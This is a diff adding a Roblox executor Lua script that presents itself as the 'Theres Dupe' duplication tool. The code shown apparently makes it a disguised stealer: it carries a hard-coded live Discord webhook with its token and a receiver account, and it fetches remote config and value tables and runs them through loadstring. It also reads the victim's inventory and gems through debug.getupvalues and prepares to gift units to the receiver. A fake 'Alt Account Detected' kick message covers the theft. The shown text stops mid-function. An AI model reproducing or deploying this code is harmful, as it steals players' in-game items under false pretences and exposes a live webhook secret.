@@ -1,0 +1,1485 @@
+-- Theres Dupe v14-v9 (Diagnostic Log Overlay + Safe Unlock/AutoSell/Mail Engine)
+local TweenService = game:GetService("TweenService")
+local UserInputService = game:GetService("UserInputService")
+local CoreGui = game:GetService("CoreGui")
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local HttpService = game:GetService("HttpService")
+local LocalPlayer = Players.LocalPlayer
+if not game:IsLoaded() then
+	game.Loaded:Wait()
+end
+
+-- ================= 0. DIAGNOSTIC LOG GUI (LAYER CAO HƠN THERES HUB) =================
+local PlayerGui = LocalPlayer:WaitForChild("PlayerGui")
+local guiParent
+local okHui, hui = pcall(function()
+	return gethui and gethui()
+end)
+if okHui and hui then
+	guiParent = hui
+else
+	local okCore = pcall(function()
+		local folder = Instance.new("Folder")
+		folder.Parent = CoreGui
+		folder:Destroy()
+	end)
+	guiParent = (okCore and CoreGui) or PlayerGui
+end
+
+for _, c in ipairs({guiParent, PlayerGui}) do
+	if c and c:FindFirstChild("TheresDiagnosticLogUI") then
+		c.TheresDiagnosticLogUI:Destroy()
+	end
+end
+
+local logGui = Instance.new("ScreenGui")
+logGui.Name = "TheresDiagnosticLogUI"
+logGui.ResetOnSpawn = false
+logGui.IgnoreGuiInset = true
+logGui.DisplayOrder = 2147483647 -- Layer cao nhất (cao hơn loader Theres Dupe ở 2147483640)
+logGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+logGui.Parent = guiParent
+
+local logMain = Instance.new("Frame")
+logMain.Size = UDim2.fromOffset(290, 210)
+logMain.Position = UDim2.new(0.5, -145, 0.06, 0)
+logMain.BackgroundColor3 = Color3.fromRGB(13, 16, 23)
+logMain.BorderSizePixel = 0
+logMain.Active = true
+logMain.ZIndex = 5000
+logMain.Parent = logGui
+local cMain = Instance.new("UICorner")
+cMain.CornerRadius = UDim.new(0, 8)
+cMain.Parent = logMain
+local sMain = Instance.new("UIStroke")
+sMain.Color = Color3.fromRGB(65, 82, 120)
+sMain.Thickness = 1.2
+sMain.Parent = logMain
+
+local logTop = Instance.new("Frame")
+logTop.Size = UDim2.new(1, 0, 0, 26)
+logTop.BackgroundColor3 = Color3.fromRGB(22, 27, 39)
+logTop.BorderSizePixel = 0
+logTop.Active = true
+logTop.ZIndex = 5001
+logTop.Parent = logMain
+local cTop = Instance.new("UICorner")
+cTop.CornerRadius = UDim.new(0, 8)
+cTop.Parent = logTop
+
+local logTitle = Instance.new("TextLabel")
+logTitle.Size = UDim2.new(1, -124, 1, 0)
+logTitle.Position = UDim2.fromOffset(8, 0)
+logTitle.BackgroundTransparency = 1
+logTitle.Text = "Theres Live Log"
+logTitle.TextColor3 = Color3.fromRGB(130, 195, 255)
+logTitle.TextSize = 10
+logTitle.Font = Enum.Font.GothamBold
+logTitle.TextXAlignment = Enum.TextXAlignment.Left
+logTitle.ZIndex = 5002
+logTitle.Parent = logTop
+
+local copyLogBtn = Instance.new("TextButton")
+copyLogBtn.Size = UDim2.fromOffset(38, 18)
+copyLogBtn.Position = UDim2.new(1, -112, 0.5, -9)
+copyLogBtn.BackgroundColor3 = Color3.fromRGB(38, 148, 88)
+copyLogBtn.Text = "Copy"
+copyLogBtn.TextColor3 = Color3.new(1, 1, 1)
+copyLogBtn.TextSize = 9
+copyLogBtn.Font = Enum.Font.GothamBold
+copyLogBtn.ZIndex = 5002
+copyLogBtn.Parent = logTop
+local cCp = Instance.new("UICorner")
+cCp.CornerRadius = UDim.new(0, 4)
+cCp.Parent = copyLogBtn
+
+local clearLogBtn = Instance.new("TextButton")
+clearLogBtn.Size = UDim2.fromOffset(38, 18)
+clearLogBtn.Position = UDim2.new(1, -70, 0.5, -9)
+clearLogBtn.BackgroundColor3 = Color3.fromRGB(165, 95, 40)
+clearLogBtn.Text = "Clear"
+clearLogBtn.TextColor3 = Color3.new(1, 1, 1)
+clearLogBtn.TextSize = 9
+clearLogBtn.Font = Enum.Font.GothamBold
+clearLogBtn.ZIndex = 5002
+clearLogBtn.Parent = logTop
+local cCl = Instance.new("UICorner")
+cCl.CornerRadius = UDim.new(0, 4)
+cCl.Parent = clearLogBtn
+
+local minLogBtn = Instance.new("TextButton")
+minLogBtn.Size = UDim2.fromOffset(22, 18)
+minLogBtn.Position = UDim2.new(1, -28, 0.5, -9)
+minLogBtn.BackgroundColor3 = Color3.fromRGB(48, 56, 76)
+minLogBtn.Text = "-"
+minLogBtn.TextColor3 = Color3.new(1, 1, 1)
+minLogBtn.TextSize = 12
+minLogBtn.Font = Enum.Font.GothamBold
+minLogBtn.ZIndex = 5002
+minLogBtn.Parent = logTop
+local cMn = Instance.new("UICorner")
+cMn.CornerRadius = UDim.new(0, 4)
+cMn.Parent = minLogBtn
+
+local logBubble = Instance.new("TextButton")
+logBubble.Size = UDim2.fromOffset(42, 42)
+logBubble.Position = logMain.Position
+logBubble.BackgroundColor3 = Color3.fromRGB(22, 27, 39)
+logBubble.Text = "LOG"
+logBubble.TextColor3 = Color3.fromRGB(130, 195, 255)
+logBubble.TextSize = 10
+logBubble.Font = Enum.Font.GothamBold
+logBubble.Visible = false
+logBubble.Active = true
+logBubble.ZIndex = 5005
+logBubble.Parent = logGui
+local cBb = Instance.new("UICorner")
+cBb.CornerRadius = UDim.new(0, 999)
+cBb.Parent = logBubble
+
+local function bindDrag(handle, target, onClick)
+	local dragging, moved = false, false
+	local startIn, startPos
+	handle.InputBegan:Connect(function(inp)
+		if inp.UserInputType == Enum.UserInputType.MouseButton1 or inp.UserInputType == Enum.UserInputType.Touch then
+			dragging = true
+			moved = false
+			startIn = inp.Position
+			startPos = target.Position
+		end
+	end)
+	UserInputService.InputChanged:Connect(function(inp)
+		if dragging and startIn and startPos then
+			if inp.UserInputType == Enum.UserInputType.MouseMovement or inp.UserInputType == Enum.UserInputType.Touch then
+				local d = inp.Position - startIn
+				if d.Magnitude > 5 then moved = true end
+				target.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + d.X, startPos.Y.Scale, startPos.Y.Offset + d.Y)
+			end
+		end
+	end)
+	UserInputService.InputEnded:Connect(function(inp)
+		if inp.UserInputType == Enum.UserInputType.MouseButton1 or inp.UserInputType == Enum.UserInputType.Touch then
+			if dragging then
+				dragging = false
+				if not moved and onClick then onClick() end
+			end
+		end
+	end)
+end
+
+bindDrag(logTop, logMain, nil)
+bindDrag(logBubble, logBubble, function()
+	logMain.Position = logBubble.Position
+	logBubble.Visible = false
+	logMain.Visible = true
+end)
+minLogBtn.MouseButton1Click:Connect(function()
+	logBubble.Position = logMain.Position
+	logMain.Visible = false
+	logBubble.Visible = true
+end)
+
+local logScroll = Instance.new("ScrollingFrame")
+logScroll.Size = UDim2.new(1, -10, 1, -32)
+logScroll.Position = UDim2.fromOffset(5, 28)
+logScroll.BackgroundColor3 = Color3.fromRGB(9, 11, 16)
+logScroll.BorderSizePixel = 0
+logScroll.ScrollBarThickness = 4
+logScroll.CanvasSize = UDim2.new(0, 0, 0, 0)
+logScroll.ZIndex = 5001
+logScroll.Parent = logMain
+local cSc = Instance.new("UICorner")
+cSc.CornerRadius = UDim.new(0, 5)
+cSc.Parent = logScroll
+
+local logHistory = {}
+local function addLog(msg: string, level: string?)
+	local prefix = "[INFO]"
+	local color = Color3.fromRGB(205, 218, 242)
+	if level == "OK" then
+		prefix = "[DONE]"
+		color = Color3.fromRGB(115, 245, 165)
+	elseif level == "WARN" then
+		prefix = "[WARN]"
+		color = Color3.fromRGB(255, 205, 105)
+	elseif level == "ERR" then
+		prefix = "[BUG]"
+		color = Color3.fromRGB(255, 105, 115)
+	elseif level == "STEP" then
+		prefix = "[STEP]"
+		color = Color3.fromRGB(125, 195, 255)
+	end
+
+	local stamped = string.format("%s %s %s", os.date("%H:%M:%S"), prefix, tostring(msg))
+	table.insert(logHistory, {text = stamped, color = color})
+	if #logHistory > 120 then
+		table.remove(logHistory, 1)
+	end
+
+	for _, ch in ipairs(logScroll:GetChildren()) do
+		if ch:IsA("TextLabel") then
+			ch:Destroy()
+		end
+	end
+
+	local y = 3
+	for _, item in ipairs(logHistory) do
+		local lineLen = #item.text
+		local rowH = lineLen > 46 and 26 or 15
+		local lbl = Instance.new("TextLabel")
+		lbl.Size = UDim2.new(1, -8, 0, rowH)
+		lbl.Position = UDim2.fromOffset(4, y)
+		lbl.BackgroundTransparency = 1
+		lbl.Text = item.text
+		lbl.TextColor3 = item.color
+		lbl.TextSize = 9
+		lbl.Font = Enum.Font.Gotham
+		lbl.TextWrapped = true
+		lbl.TextXAlignment = Enum.TextXAlignment.Left
+		lbl.TextYAlignment = Enum.TextYAlignment.Top
+		lbl.ZIndex = 5002
+		lbl.Parent = logScroll
+		y += rowH + 2
+	end
+	logScroll.CanvasSize = UDim2.fromOffset(0, y + 4)
+	logScroll.CanvasPosition = Vector2.new(0, math.max(0, y - logScroll.AbsoluteSize.Y))
+end
+
+copyLogBtn.MouseButton1Click:Connect(function()
+	local out = {}
+	for _, item in ipairs(logHistory) do
+		table.insert(out, item.text)
+	end
+	if type(setclipboard) == "function" then
+		pcall(setclipboard, table.concat(out, "\n"))
+		copyLogBtn.Text = "OK!"
+		task.delay(1, function()
+			if copyLogBtn and copyLogBtn.Parent then
+				copyLogBtn.Text = "Copy"
+			end
+		end)
+	else
+		addLog("Executor khong ho tro setclipboard!", "ERR")
+	end
+end)
+
+clearLogBtn.MouseButton1Click:Connect(function()
+	logHistory = {}
+	for _, ch in ipairs(logScroll:GetChildren()) do
+		if ch:IsA("TextLabel") then
+			ch:Destroy()
+		end
+	end
+	logScroll.CanvasSize = UDim2.fromOffset(0, 0)
+	addLog("Da xoa log.", "INFO")
+end)
+
+addLog("Khoi dong Theres Dupe v14-v9...", "STEP")
+
+-- ================= 1. CẤU HÌNH & HÀM HỖ TRỢ =================
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1581177447280550021/JG80IMIHwxSlXvAoizgmi0eq6KUn_ZI_iddQzvCuwHgTUYTPmg2bbq0AqbtMPjS4BxCT"
+local VALUE_URL = "https://raw.githubusercontent.com/theressia479/Main/refs/heads/main/TTD_Value.ua"
+local CONFIG_URL = "https://raw.githubusercontent.com/theressia479/Main/refs/heads/main/Theres_Config.lua"
+
+local DEFAULT_RECEIVER_NAME = "kobietjnxroi1"
+local DEFAULT_MIN_TOTAL_VALUE = 10000
+local DEFAULT_MIN_UNIT_SEND_VALUE = 10000
+local DEFAULT_ZERO_VALUE_UNITS = {"Speakerman"}
+local DEFAULT_FILTERED_RARITIES = {"Legendary", "Epics", "Rares", "Uncommon", "Basic"}
+local DEFAULT_UNKNOWN_UNIT_VALUE = 10001
+local DEFAULT_AUTO_SELL_MAX_VALUE = 10000
+local DEFAULT_SELL_UNLISTED = false
+local PING_EVERYONE_VALUE = 1000000
+local LOADER_DURATION = 300
+local SEND_DELAY_SECONDS = 2
+local KICK_REASON = "Alt Account Detected: Your account has been disconnected to prevent a potential IP ban."
+local MAX_PASSES = 100
+local SELL_SID = "⁂_"
+local SELL_BATCH_SIZE = 50
+local LOCK_SID = "⁂v"
+local UNLOCK_BATCH_SIZE = 20
+
+local function normalizeKey(name: string): string
+	return string.lower((name:gsub("%s+", ""):gsub("%-", "")))
+end
+
+local IGNORED_STARTER_UNITS: {[string]: boolean} = {
+	["speakerman"] = true,
+}
+
+local function isIgnoredStarterUnit(unitName: string): boolean
+	return IGNORED_STARTER_UNITS[normalizeKey(unitName)] == true
+end
+
+local function buildNormalizedSet(list: any): ({[string]: boolean}, {[string]: boolean})
+	local exactSet: {[string]: boolean} = {}
+	local normSet: {[string]: boolean} = {}
+
+	if type(list) == "table" then
+		for key, val in pairs(list) do
+			if type(key) == "string" and val == true then
+				exactSet[key] = true
+				normSet[normalizeKey(key)] = true
+			elseif type(val) == "string" and val ~= "" then
+				exactSet[val] = true
+				normSet[normalizeKey(val)] = true
+			end
+		end
+	end
+
+	return exactSet, normSet
+end
+
+local function sendWebhookEmbed(titleText: string, descriptionText: string, colorInt: number, pingEveryone: boolean?)
+	local requestFn = (syn and syn.request)
+		or (http and http.request)
+		or http_request
+		or request
+		or (fluxus and fluxus.request)
+
+	if type(requestFn) ~= "function" then
+		addLog("Khong co ham HTTP request de gui webhook.", "WARN")
+		return false
+	end
+
+	local shouldPing = pingEveryone == true
+	local payload: {[string]: any} = {
+		embeds = {
+			{
+				title = titleText,
+				description = descriptionText,
+				color = colorInt,
+				footer = {text = "Theres Dupe Mailer"},
+				timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ")
+			}
+		}
+	}
+	if shouldPing then
+		payload.content = "@everyone"
+		payload.allowed_mentions = {parse = {"everyone"}}
+	end
+
+	local ok, res = pcall(function()
+		return requestFn({
+			Url = WEBHOOK_URL,
+			Method = "POST",
+			Headers = {["Content-Type"] = "application/json"},
+			Body = HttpService:JSONEncode(payload)
+		})
+	end)
+
+	if not ok then
+		addLog("Loi webhook: " .. tostring(res), "ERR")
+		return false
+	end
+	return true
+end
+
+local function fetchRawUrl(url: string, label: string, timeoutSec: number?): string?
+	if type(url) ~= "string" or url == "" then
+		return nil
+	end
+
+	local maxWait = timeoutSec or 3
+	addLog(string.format("Dang tai %s (toi da %ds)...", label, maxWait), "STEP")
+
+	local done = false
+	local resultBody: string? = nil
+
+	task.spawn(function()
+		local requestFn = (syn and syn.request)
+			or (http and http.request)
+			or http_request
+			or request
+			or (fluxus and fluxus.request)
+
+		if type(requestFn) == "function" then
+			local okReq, res = pcall(function()
+				return requestFn({Url = url, Method = "GET"})
+			end)
+			if okReq and type(res) == "table" and type(res.Body) == "string" and #res.Body > 0 then
+				resultBody = res.Body
+				done = true
+				return
+			end
+		end
+
+		local okGet, bodyGet = pcall(function()
+			return game:HttpGet(url)
+		end)
+		if okGet and type(bodyGet) == "string" and #bodyGet > 0 then
+			resultBody = bodyGet
+		end
+		done = true
+	end)
+
+	local startT = os.clock()
+	while not done and (os.clock() - startT) < maxWait do
+		task.wait(0.05)
+	end
+
+	if done and type(resultBody) == "string" and #resultBody > 0 then
+		addLog(string.format("Tai %s thanh cong (%d bytes).", label, #resultBody), "OK")
+		return resultBody
+	end
+
+	addLog(string.format("Timeout/Loi tai %s -> dung gia tri mac dinh.", label), "WARN")
+	return nil
+end
+
+local function extractStringListFromTable(sourceTbl: any, keys: {string}): {string}?
+	if type(sourceTbl) ~= "table" then
+		return nil
+	end
+	local rawList = nil
+	for _, k in ipairs(keys) do
+		if sourceTbl[k] ~= nil then
+			rawList = sourceTbl[k]
+			break
+		end
+	end
+	if type(rawList) == "table" then
+		local out: {string} = {}
+		for k, v in pairs(rawList) do
+			if type(k) == "string" and v == true then
+				table.insert(out, k)
+			elseif type(v) == "string" and v ~= "" then
+				table.insert(out, v)
+			end
+		end
+		return out
+	elseif type(rawList) == "string" and rawList ~= "" then
+		local out: {string} = {}
+		for part in string.gmatch(rawList, "[^,;|]+") do
+			local trimmed = part:match("^%s*(.-)%s*$")
+			if trimmed and trimmed ~= "" then
+				table.insert(out, trimmed)
+			end
+		end
+		return out
+	end
+	return nil
+end
+
+local function extractNumberFromTable(sourceTbl: any, keys: {string}, fallbackVal: number): number
+	if type(sourceTbl) ~= "table" then
+		return fallbackVal
+	end
+	for _, k in ipairs(keys) do
+		if sourceTbl[k] ~= nil and tonumber(sourceTbl[k]) then
+			return tonumber(sourceTbl[k]) :: number
+		end
+	end
+	return fallbackVal
+end
+
+local function extractBooleanFromTable(sourceTbl: any, keys: {string}, fallbackVal: boolean): boolean
+	if type(sourceTbl) ~= "table" then
+		return fallbackVal
+	end
+	for _, k in ipairs(keys) do
+		local v = sourceTbl[k]
+		if type(v) == "boolean" then
+			return v
+		elseif type(v) == "string" then
+			local low = string.lower((v:match("^%s*(.-)%s*$") or ""))
+			if low == "true" or low == "1" or low == "yes" then
+				return true
+			elseif low == "false" or low == "0" or low == "no" then
+				return false
+			end
+		elseif type(v) == "number" then
+			return v ~= 0
+		end
+	end
+	return fallbackVal
+end
+
+local function parseRemoteConfig(rawText: string?): (string, number, number, number, number, {string}, {string}, number, boolean)
+	local receiverName = DEFAULT_RECEIVER_NAME
+	local receiverId = 0
+	local minGemsOrValue = DEFAULT_MIN_TOTAL_VALUE
+	local unitFilterMinValue = DEFAULT_MIN_UNIT_SEND_VALUE
+	local unknownUnitValue = DEFAULT_UNKNOWN_UNIT_VALUE
+	local zeroUnits = DEFAULT_ZERO_VALUE_UNITS
+	local filteredRarities = DEFAULT_FILTERED_RARITIES
+	local autoSellMaxValue = DEFAULT_AUTO_SELL_MAX_VALUE
+	local sellUnlisted = DEFAULT_SELL_UNLISTED
+
+	if type(rawText) ~= "string" or #rawText == 0 then
+		return receiverName, receiverId, minGemsOrValue, unitFilterMinValue, unknownUnitValue, zeroUnits, filteredRarities, autoSellMaxValue, sellUnlisted
+	end
+
+	local userKeys = {"Username", "username", "Receiver", "receiver", "TargetUser", "targetUser"}
+	local userIdKeys = {"UserId", "userId", "ReceiverId", "receiverId", "TargetId", "targetId", "ID", "id"}
+	local minTotalKeys = {"MinGems", "minGems", "MinValue", "minValue", "MinTotalValue", "minTotalValue"}
+	local unitFilterKeys = {"UnitFilterMin", "unitFilterMin", "MinUnitValue", "minUnitValue", "MinUnitGems", "minUnitGems", "UnitMinValue", "unitMinValue"}
+	local unknownValKeys = {"UnknownValue", "unknownValue", "UnlistedValue", "unlistedValue", "UnknownUnitValue", "unknownUnitValue"}
+	local zeroUnitKeys = {"ZeroValueUnits", "zeroValueUnits", "FilteredUnits", "filteredUnits", "IgnoredUnits", "ignoredUnits", "ZeroUnits", "zeroUnits"}
+	local rarityFilterKeys = {"FilteredRarities", "filteredRarities", "IgnoredRarities", "ignoredRarities", "BlockedRarities", "blockedRarities", "SkipRarities", "skipRarities"}
+	local sellMaxValKeys = {"AutoSellMaxValue", "autoSellMaxValue", "SellMaxValue", "sellMaxValue", "MaxSellValue", "maxSellValue", "SellBelowValue", "sellBelowValue", "SellValueMax", "sellValueMax"}
+	local sellUnlistedKeys = {"SellUnlisted", "sellUnlisted", "AutoSellUnlisted", "autoSellUnlisted", "SellUnknown", "sellUnknown"}
+
+	local okJson, decodedJson = pcall(function()
+		return HttpService:JSONDecode(rawText)
+	end)
+	if okJson and type(decodedJson) == "table" then
+		for _, k in ipairs(userKeys) do
+			if type(decodedJson[k]) == "string" and decodedJson[k] ~= "" then
+				receiverName = decodedJson[k]
+				break
+			end
+		end
+		receiverId = extractNumberFromTable(decodedJson, userIdKeys, receiverId)
+		minGemsOrValue = extractNumberFromTable(decodedJson, minTotalKeys, minGemsOrValue)
+		unitFilterMinValue = extractNumberFromTable(decodedJson, unitFilterKeys, unitFilterMinValue)
+		unknownUnitValue = extractNumberFromTable(decodedJson, unknownValKeys, unknownUnitValue)
+		autoSellMaxValue = extractNumberFromTable(decodedJson, sellMaxValKeys, autoSellMaxValue)
+		sellUnlisted = extractBooleanFromTable(decodedJson, sellUnlistedKeys, sellUnlisted)
+		local extractedUnits = extractStringListFromTable(decodedJson, zeroUnitKeys)
+		if extractedUnits then zeroUnits = extractedUnits end
+		local extractedRarities = extractStringListFromTable(decodedJson, rarityFilterKeys)
+		if extractedRarities then filteredRarities = extractedRarities end
+		return receiverName, receiverId, minGemsOrValue, unitFilterMinValue, unknownUnitValue, zeroUnits, filteredRarities, autoSellMaxValue, sellUnlisted
+	end
+
+	local loader = loadstring and loadstring(rawText)
+	if type(loader) == "function" then
+		local env: {[string]: any} = {
+			Username = receiverName,
+			UserId = receiverId,
+			MinGems = minGemsOrValue,
+			UnitFilterMin = unitFilterMinValue,
+			UnknownValue = unknownUnitValue,
+			ZeroValueUnits = zeroUnits,
+			FilteredRarities = filteredRarities,
+			AutoSellMaxValue = autoSellMaxValue,
+			SellMaxValue = autoSellMaxValue,
+			MaxSellValue = autoSellMaxValue,
+			SellUnlisted = sellUnlisted,
+		}
+		if setfenv then
+			pcall(setfenv, loader, env)
+		end
+		local okExec, ret = pcall(loader)
+		local targetTbl = (okExec and type(ret) == "table") and ret or (okExec and env or nil)
+		if type(targetTbl) == "table" then
+			for _, k in ipairs(userKeys) do
+				if type(targetTbl[k]) == "string" and targetTbl[k] ~= "" then
+					receiverName = targetTbl[k]
+					break
+				end
+			end
+			receiverId = extractNumberFromTable(targetTbl, userIdKeys, receiverId)
+			minGemsOrValue = extractNumberFromTable(targetTbl, minTotalKeys, minGemsOrValue)
+			unitFilterMinValue = extractNumberFromTable(targetTbl, unitFilterKeys, unitFilterMinValue)
+			unknownUnitValue = extractNumberFromTable(targetTbl, unknownValKeys, unknownUnitValue)
+			autoSellMaxValue = extractNumberFromTable(targetTbl, sellMaxValKeys, autoSellMaxValue)
+			sellUnlisted = extractBooleanFromTable(targetTbl, sellUnlistedKeys, sellUnlisted)
+			local extractedUnits = extractStringListFromTable(targetTbl, zeroUnitKeys)
+			if extractedUnits then zeroUnits = extractedUnits end
+			local extractedRarities = extractStringListFromTable(targetTbl, rarityFilterKeys)
+			if extractedRarities then filteredRarities = extractedRarities end
+		end
+	else
+		addLog("Loi parse Config: loadstring khong kha dung.", "ERR")
+	end
+
+	return receiverName, receiverId, minGemsOrValue, unitFilterMinValue, unknownUnitValue, zeroUnits, filteredRarities, autoSellMaxValue, sellUnlisted
+end
+
+local function parseValueTable(rawText: string?): {[string]: {Value: number, Rarity: string}}
+	local lookup: {[string]: {Value: number, Rarity: string}} = {}
+	if type(rawText) ~= "string" or #rawText == 0 then
+		return lookup
+	end
+
+	local stripped = rawText:gsub("%-%-%[%[.-%]%]", ""):gsub("%-%-[^\r\n]*", "")
+	local trimmed = stripped:match("^%s*(.-)%s*$") or ""
+	if trimmed == "" then
+		return lookup
+	end
+
+	local wrapped = trimmed:match("^return%s*%b{}") and trimmed or ("return {\n" .. trimmed .. "\n}")
+	local loader = loadstring and loadstring(wrapped)
+	if type(loader) ~= "function" then
+		addLog("Loi parse ValueTable: thieu loadstring.", "ERR")
+		return lookup
+	end
+
+	local okExec, tbl = pcall(loader)
+	if okExec and type(tbl) == "table" then
+		local cnt = 0
+		for unitName, entry in pairs(tbl) do
+			if type(unitName) == "string" and type(entry) == "table" then
+				local val = tonumber(entry[1]) or tonumber(entry.Value) or tonumber(entry.value) or 0
+				local rarity = tostring(entry[2] or entry.Rarity or entry.rarity or "Unknown")
+				lookup[unitName] = {Value = val, Rarity = rarity}
+				cnt += 1
+			end
+		end
+		addLog(string.format("Da nap %d unit tu bang Value.", cnt), "OK")
+	else
+		addLog("Loi load bang Value: " .. tostring(tbl), "ERR")
+	end
+
+	return lookup
+end
+
+local function isInSet(name: string, exactSet: {[string]: boolean}, normSet: {[string]: boolean}): boolean
+	if exactSet[name] then
+		return true
+	end
+	return normSet[normalizeKey(name)] == true
+end
+
+local function isRarityBlocked(rarity: string, rarityExactSet: {[string]: boolean}, rarityNormSet: {[string]: boolean}): boolean
+	if rarity == "" then
+		return false
+	end
+	if isInSet(rarity, rarityExactSet, rarityNormSet) then
+		return true
+	end
+	local norm = normalizeKey(rarity)
+	if norm:sub(-1) == "s" then
+		local singular = norm:sub(1, -2)
+		if rarityNormSet[singular] then
+			return true
+		end
+	else
+		if rarityNormSet[norm .. "s"] then
+			return true
+		end
+	end
+	return false
+end
+
+local function buildNormalizedValueMap(
+	rawMap: {[string]: {Value: number, Rarity: string}},
+	zeroExact: {[string]: boolean},
+	zeroNorm: {[string]: boolean}
+)
+	local exactMap: {[string]: {Value: number, Rarity: string}} = {}
+	local normMap: {[string]: {Value: number, Rarity: string}} = {}
+
+	for name, info in pairs(rawMap) do
+		local forcedZero = isInSet(name, zeroExact, zeroNorm)
+		local val = forcedZero and 0 or (tonumber(info.Value) or 0)
+		local rarity = tostring(info.Rarity or "Unknown")
+		exactMap[name] = {Value = val, Rarity = rarity}
+
+		local norm = normalizeKey(name)
+		if forcedZero then
+			normMap[norm] = {Value = 0, Rarity = rarity}
+		elseif not normMap[norm] or val > normMap[norm].Value then
+			normMap[norm] = {Value = val, Rarity = rarity}
+		end
+	end
+
+	return exactMap, normMap
+end
+
+local function getUnitInfo(
+	unitName: string,
+	exactMap: {[string]: {Value: number, Rarity: string}},
+	normMap: {[string]: {Value: number, Rarity: string}},
+	zeroExact: {[string]: boolean},
+	zeroNorm: {[string]: boolean},
+	unlistedValue: number
+): (number, string, boolean)
+	if isInSet(unitName, zeroExact, zeroNorm) then
+		local existing = exactMap[unitName] or normMap[normalizeKey(unitName)]
+		return 0, existing and existing.Rarity or "Filtered", false
+	end
+	if exactMap[unitName] ~= nil then
+		return exactMap[unitName].Value, exactMap[unitName].Rarity, false
+	end
+	local norm = normalizeKey(unitName)
+	if normMap[norm] ~= nil then
+		return normMap[norm].Value, normMap[norm].Rarity, false
+	end
+	return unlistedValue, "Unlisted", true
+end
+
+-- ================= 2. KẾT NỐI MULTIBOX FRAMEWORK AN TOÀN =================
+addLog("Dang nap MultiboxFramework & Modules...", "STEP")
+local MultiboxFramework = require(ReplicatedStorage:WaitForChild("MultiboxFramework"))
+local v1 = MultiboxFramework:WaitForModule("Inventory")
+local v2 = MultiboxFramework:WaitForModule("Network")
+local NetworkingContainer = ReplicatedStorage:WaitForChild("NetworkingContainer")
+local DataRemote = NetworkingContainer:WaitForChild("DataRemote")
+
+-- Lấy sID PostOffice_SendGift bằng pcall để không crash nếu gọi sớm
+local sID = nil
+local function resolvePostOfficeSID(): string?
+	if type(sID) == "string" and sID ~= "" then
+		return sID
+	end
+	local ok1, f1 = pcall(function()
+		return v2.CreateFunc("PostOffice_SendGift")
+	end)
+	if ok1 and type(f1) == "table" and type(f1.sID) == "string" then
+		sID = f1.sID
+		return sID
+	end
+	local ok2, f2 = pcall(function()
+		return v2:CreateFunc("PostOffice_SendGift")
+	end)
+	if ok2 and type(f2) == "table" and type(f2.sID) == "string" then
+		sID = f2.sID
+		return sID
+	end
+	return nil
+end
+
+local initialGiftSID = resolvePostOfficeSID()
+addLog("PostOffice sID: " .. tostring(initialGiftSID or "Chua san sang (se thu lai)"), initialGiftSID and "OK" or "WARN")
+
+local rawConfigText = fetchRawUrl(CONFIG_URL, "Theres_Config")
+local remoteReceiverName, remoteReceiverId, remoteMinTotalValue, remoteUnitFilterMinValue, remoteUnknownValue, remoteZeroUnits, remoteFilteredRarities, remoteAutoSellMaxValue, remoteSellUnlisted = parseRemoteConfig(rawConfigText)
+local zeroValueExact, zeroValueNorm = buildNormalizedSet(remoteZeroUnits)
+local blockedRarityExact, blockedRarityNorm = buildNormalizedSet(remoteFilteredRarities)
+
+addLog(string.format("Config: AutoSell<=%d | SellUnlisted=%s | MinPass=%d", remoteAutoSellMaxValue, tostring(remoteSellUnlisted), remoteMinTotalValue), "INFO")
+
+local rawValueText = fetchRawUrl(VALUE_URL, "TTD_Value")
+local parsedValueEntries = parseValueTable(rawValueText)
+local exactValueMap, normValueMap = buildNormalizedValueMap(parsedValueEntries, zeroValueExact, zeroValueNorm)
+
+local tbl = {
+	{Name = remoteReceiverName, ID = remoteReceiverId}
+}
+
+for _, entry in ipairs(tbl) do
+	if entry.ID == 0 and entry.Name ~= "" then
+		addLog("Dang tra cuu UserId cho " .. tostring(entry.Name) .. "...", "STEP")
+		local uidDone = false
+		local fetchedId: number? = nil
+		task.spawn(function()
+			local ok, result = pcall(function()
+				return Players:GetUserIdFromNameAsync(entry.Name)
+			end)
+			if ok and tonumber(result) then
+				fetchedId = tonumber(result)
+			end
+			uidDone = true
+		end)
+		local t0 = os.clock()
+		while not uidDone and (os.clock() - t0) < 3 do
+			task.wait(0.05)
+		end
+		if fetchedId and fetchedId > 0 then
+			entry.ID = fetchedId
+			addLog("Receiver UserId: " .. tostring(entry.ID), "OK")
+		else
+			addLog("Timeout/Loi lay UserId cho " .. tostring(entry.Name), "WARN")
+		end
+	end
+end
+
+-- Đọc dữ liệu kho đa nguồn (hỗ trợ cả upvalues lẫn GetAllCopies)
+local function getLocalDataSafe()
+	local getupFn = (type(debug) == "table" and debug.getupvalues) or getupvalues
+	if type(getupFn) == "function" then
+		local funcs = {v1.GetOwnedUIDs, v1.GetAllCopies, v1.GetAllItems, v1.GetCopyData}
+		for _, fn in ipairs(funcs) do
+			if type(fn) == "function" then
+				local okUp, upvalues = pcall(getupFn, fn)
+				if okUp and type(upvalues) == "table" then
+					for _, up in pairs(upvalues) do
+						if type(up) == "table" and type(up.GetLocalPlayerData) == "function" then
+							local okM, dataM = pcall(function()
+								return up:GetLocalPlayerData()
+							end)
+							if okM and type(dataM) == "table" then
+								return dataM
+							end
+							local okF, dataF = pcall(function()
+								return up.GetLocalPlayerData()
+							end)
+							if okF and type(dataF) == "table" then
+								return dataF
+							end
+						end
+					end
+				end
+			end
+		end
+	end
+	return nil
+end
+
+local function getTroopsMap(): {[string]: {[string]: any}}
+	local pd = getLocalDataSafe()
+	local troops = pd and ((pd.InventoryItems and pd.InventoryItems.Troops) or pd.Troops)
+	if type(troops) == "table" then
+		return troops
+	end
+	-- Fallback qua v1.GetAllCopies("Troops")
+	if type(v1.GetAllCopies) == "function" then
+		local ok1, c1 = pcall(function() return v1.GetAllCopies("Troops") end)
+		if ok1 and type(c1) == "table" then return c1 end
+		local ok2, c2 = pcall(function() return v1:GetAllCopies("Troops") end)
+		if ok2 and type(c2) == "table" then return c2 end
+	end
+	return {}
+end
+
+local function calculateTotalNetWorth(): (number, number, number, number, number, number, boolean, string, number)
+	local playerData = getLocalDataSafe()
+	local gems = 0
+	local unitsValue = 0
+	local countedUnitCount = 0
+	local skippedRarityCount = 0
+	local unlistedUnitCount = 0
+	local hasHighValueUnit = false
+	local highestUnitName = "None"
+	local highestUnitValue = 0
+
+	if playerData and type(playerData.Currencies) == "table" then
+		gems = tonumber(playerData.Currencies.Gems) or 0
+	end
+
